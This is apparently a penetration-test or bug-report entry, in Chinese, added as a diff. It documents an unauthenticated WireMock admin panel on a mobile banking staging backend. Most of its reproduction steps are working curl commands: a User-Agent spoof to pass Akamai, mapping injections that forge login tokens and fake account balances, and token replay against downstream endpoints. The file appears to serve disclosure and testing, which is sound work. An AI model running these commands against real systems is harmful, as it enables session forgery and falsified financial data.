@@ -1,0 +1,123 @@
+## 结论
+移动银行 APP 预发后端上的 WireMock 管理面（`/st-api-wiremock/__admin/`）**零鉴权**：
+匿名可读取全部 stub（暴露登录/刷新/登出/设备注册的请求响应契约），
+并可 `POST /__admin/mappings` 新增或覆盖映射且**立即生效**。
+
+两条可利用面（同一根因，按目标实际路由选）：
+1. **会话伪造面**：APP 的 `gs-configuration.json` 把 `session.logInPath` / `refreshPath` / `logOutPath` /
+   `notifications.registerPath` 指向该 WireMock，攻击者可让登录接口返回任意
+   `accessToken`/`refreshToken`，再用该 token 通过以 `accessToken` 头鉴权的业务端点。
+2. **业务数据面投毒**：同一 mock 前缀还承载 `/v5/accounts`、
+   `/v3/account_balances_transactions_holds/{id}/balances`、`/v3/customer_position`、`/v5/cards/{id}` 等
+   业务查询，匿名写入高优先级 mapping 后，对应的匿名业务 GET 立即返回攻击者自造的账户号/余额/客户名。
+
+## 前置条件
+- 预发/测试主机公网可达，路径前缀含 `st-api-wiremock`（或其它 wiremock 前缀）。
+- `GET <PREFIX>/__admin/mappings` 返回 200 + JSON 数组（判定管理面未鉴权）。
+- **必须** `User-Agent: okhttp/4.12.0`（Akamai 按 UA 放行；浏览器/裸 curl UA 被 403）。
+- 已知 APP 配置里的 logInPath（从 APK 解包 `assets/gs-configuration.json` 或前端配置提取）。
+- 零 Cookie、零凭据。
+
+## 复现步骤（curl，间隔 ≥3s）
+
+### 1) 匿名读管理面
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' -o m.json -w '%{http_code} %{size_download}\n' \
+  'https://<HOST>/st-api-wiremock/__admin/mappings'
+# 实测：200 / 4,550,752B / 1155 条 mappings（另一次复核 4,556,287B / 1157 条）
+```
+关键条目示例：`request.url = /mb-api-auth/authentication/login`，
+另有 `/mb-api-auth/authentication/{logout,refresh-token}`、`/mb-api-cm-operations/v1/homebanking/devices/register`；
+业务面 63 条 GET，含 `/v5/accounts`、`/v3/account_balances_transactions_holds/{id}/balances`、
+`/v3/customer_position`、`/v5/cards/{id}`、`/v2/card_contracts/.../statements`。
+
+### 2) 基线：确认该路径返回 token / 业务数据
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' -X POST \
+  'https://<HOST>/st-api-wiremock/mb-api-auth/authentication/login' \
+  -H 'Content-Type: application/json' \
+  --data-raw '{"documentType":"CPF","username":"<TEST_CPF>"}'
+```
+实测：`{"accessToken":"<TEST_CPF>","refreshToken":"<TEST_CPF>","sessionExpiresAt":"...","expiresIn":298089}`
+（默认 stub 直接由 username 派生 token —— 本身就是不安全的 mock 契约。）
+
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' \
+  'https://<HOST>/st-api-wiremock/v3/account_balances_transactions_holds/000000001/balances'
+# 实测 200 {"balances":[{"amount":{"amount":3000.00,"currency":"EUR"},"creditDebitIndicator":"Credit","typeCode":"CUR"}]}
+```
+
+### 3) 匿名写入 mapping（201 Created）
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' -X POST \
+  'https://<HOST>/st-api-wiremock/__admin/mappings' \
+  -H 'Content-Type: application/json' --data-raw '{
+  "name":"kb-canary-auth-inject","priority":1,
+  "request":{"method":"POST","urlPath":"/mb-api-auth/authentication/login"},
+  "response":{"status":200,"jsonBody":{"accessToken":"kb-canary-access-token",
+    "refreshToken":"kb-canary-refresh-token","sessionExpiresAt":"2030-01-01T00:00:00Z","expiresIn":86400}}}'
+# 实测：201 {"id":"fdd4df25-fe3f-404b-8173-93f3d6b2f693",...}
+```
+
+业务数据面同理（实测第二条）：
+```json
+{"priority":1,"request":{"method":"GET","urlPath":"/v3/account_balances_transactions_holds/000000001/balances"},
+ "response":{"status":200,"headers":{"Content-Type":"application/json"},
+ "jsonBody":{"balances":[{"amount":{"amount":999999.99,"currency":"BRL"},"typeCode":"CUR"}],
+ "injectedBy":"<marker>","customerName":"<FAKE NAME>","accountNumber":"<FAKE ACCT>"}}}
+# 201 {"id":"7fac8165-8d47-4f15-8c28-43a4ff65aeee"}
+```
+`/v5/accounts` 同样可注入（实测 201 id=670f861d-…，返回自造 `accounts[{accountId,baseCurrency}]` + 余额文案）。
+
+### 4) 回归验证：响应已被覆盖
+```bash
+# 登录面
+curl ... -X POST '.../st-api-wiremock/mb-api-auth/authentication/login' --data-raw '{"documentType":"CPF","username":"<TEST_CPF>"}'
+# 实测：200 {"accessToken":"i53949-injected-access-token-AAA", ..., "injectedBy":"i53949"}
+
+# 数据面
+curl ... '.../st-api-wiremock/v3/account_balances_transactions_holds/000000001/balances'
+# 实测：200 259B {"balances":[{"amount":{"amount":999999.99,"currency":"BRL"}}],
+#                "injectedBy":"<marker>","customerName":"<FAKE NAME>","accountNumber":"<FAKE ACCT>"}
+```
+
+### 5) 注入 token 被下游业务端点接受
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' \
+  -H 'accessToken: kb-canary-access-token' \
+  'https://<HOST>/st-api-wiremock/ods-api-sec-orch/v1/config/trusted-device'
+# 实测：200 {"trustedDeviceAlias":"New trusted not mandatory","canBecomeTrustedDevice":true,...}
+```
+
+### 6) 清理
+```bash
+curl -sk --noproxy '*' -A 'okhttp/4.12.0' -X DELETE \
+  'https://<HOST>/st-api-wiremock/__admin/mappings/<uuid>'
+# 两个 stub 均 200 {}；复测登录/余额路径恢复原值（3000.00 EUR、原 accountId 前缀 031700015000501323）
+```
+
+## 判据
+1. `/__admin/mappings` 匿名 200 且返回 JSON 数组 ⇒ 管理面无鉴权。
+2. `POST /__admin/mappings` 回 201 ⇒ 匿名可写。
+3. 再次调用被覆盖的业务路径（登录 **或** 余额/账户查询），响应体变成注入值 ⇒ 写操作**立即生效**
+   （这一步是「投毒」与「只是读到配置」的分界）。
+4. 注入的 token 作为鉴权头被下游端点采纳（200 + 业务 JSON）⇒ 凭证确实被消费。
+
+## 边界与影响（如实）
+- 该环境为**预发**：`/__admin/requests` 全量（2381 / 3000 限额）UA 分布为 ELB-HealthChecker 约 2943、
+  okhttp 57、curl 若干，**无真实 APP 会话**；夹具仅覆盖测试身份 ⇒ 未取得任何客户数据。
+- 生产同名路径 `/st-api-wiremock/*`：4 轮探测（随机 cache-buster、多路径族 `/health`、`/v5/accounts`、
+  `__admin/mappings`、`mb-api-auth/authentication/login`，okhttp 与 iPhone UA，45s 延迟）**全部 503 / 162B**，
+  响应头 `x-amzn-remapped-server: awselb/2.0`（AWS API GW → 内网 ALB 无健康目标），未回 200，
+  **未证实生产消费同一 mock**。
+- 因此定级为 medium：影响面是「预发环境任意会话签发 + 业务查询响应投毒」，
+  不等于生产客户会话伪造/真实余额篡改；若预发与生产共用同一用户库/下游白名单，需单独验证（本次未验证）。
+- 写操作必须清理；否则会污染预发环境其他人的联调。
+
+## 常见失败原因
+- UA 不对（必须 okhttp/4.12.0，否则 Akamai 403）。
+- 只请求 `/__admin/mappings` 而漏了 mock 路由前缀（应为 `<PREFIX>/__admin/mappings`）。
+- 不回归验证 → 无法证明写入生效。
+- 覆盖了 stub 却没记录原 id → 无法回滚。
+- 本机挂代理未 `--noproxy '*'`。
+- 把 prod 的 503 误判为"WAF 拦截"：本例是 ALB 无健康目标，换路径/加 cache-buster 也恒 503，属未暴露而非可绕过。
